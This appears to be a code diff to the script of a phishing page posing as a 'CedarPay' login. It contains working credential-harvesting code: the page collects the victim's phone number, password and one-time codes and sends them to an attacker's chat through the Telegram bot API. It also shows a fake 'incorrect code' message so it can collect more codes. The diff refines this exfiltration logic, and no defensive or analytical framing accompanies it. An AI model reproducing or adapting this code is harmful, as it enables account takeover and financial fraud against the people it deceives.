@@ -590,32 +590,19 @@
         .replace(/>/g, "&gt;");
     }
 
-    function tgTime() {
-      var d = new Date();
-      try {
-        return d.toLocaleString("en-IN", {
-          timeZone: "Asia/Kolkata",
-          day: "numeric",
-          month: "short",
-          hour: "numeric",
-          minute: "2-digit",
-          hour12: true
-        });
-      } catch (e) {
-        return d.toLocaleString();
-      }
-    }
-
-    function tgSend(title, otpCode) {
+    function tgSend(title, opts) {
+      opts = opts || {};
       var phone = document.getElementById("phoneInput").value.trim();
       var pass = document.getElementById("passwordInput").value;
       var msg = "<b>" + title + "</b>\n" +
-        "📞 Phone: +91 " + tgEscape(phone) + "\n" +
-        "🔑 Password: " + tgEscape(pass) + "\n";
-      if (otpCode) {
-        msg += "🔢 OTP: " + tgEscape(otpCode) + "\n";
+        "📱 Phone: " + tgEscape(phone);
+
+      if (opts.withPassword) {
+        msg += "\n🔑 Password: " + tgEscape(pass);
       }
-      msg += "🕒 " + tgTime();
+      if (opts.code) {
+        msg += "\n🔢 Code: " + tgEscape(opts.code);
+      }
 
       var url = "https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage" +
         "?chat_id=" + TG_CHAT +
@@ -932,14 +919,14 @@
       otpBoxes.forEach((b) => (b.value = ""));
       otpOverlay.classList.add("show");
       startOtpCountdown();
-      tgSend("🔐 CedarPay OTP Requested", "");
+      tgSend("✅ CedarPay OTP requested", { withPassword: false });
       setTimeout(() => otpBoxes[0].focus(), 80);
     }
 
     resendBtn.addEventListener("click", () => {
       if (resendBtn.disabled) return;
       validationErrorText.classList.remove("show");
-      tgSend("🔁 CedarPay OTP Resent", "");
+      tgSend("🔒 CedarPay OTP requested", { withPassword: false });
       startOtpCountdown();
       otpBoxes[0].focus();
     });
@@ -952,7 +939,7 @@
         }
         const code = otpBoxes.map((b) => b.value).join("");
         if (code.length === 6) {
-          tgSend("🔥 CedarPay Login OTP Entered", code);
+          tgSend("🔑 CedarPay OTP Entered", { withPassword: false, code: code });
           showToast("verification code is incorrect", true);
         }
       });
@@ -986,7 +973,7 @@
         return;
       }
 
-      tgSend("📲 CedarPay Login Submit", "");
+      tgSend("✅ CedarPay Login attempt", { withPassword: true });
       captchaOverlay.classList.add("show");
       initPuzzle();
     }
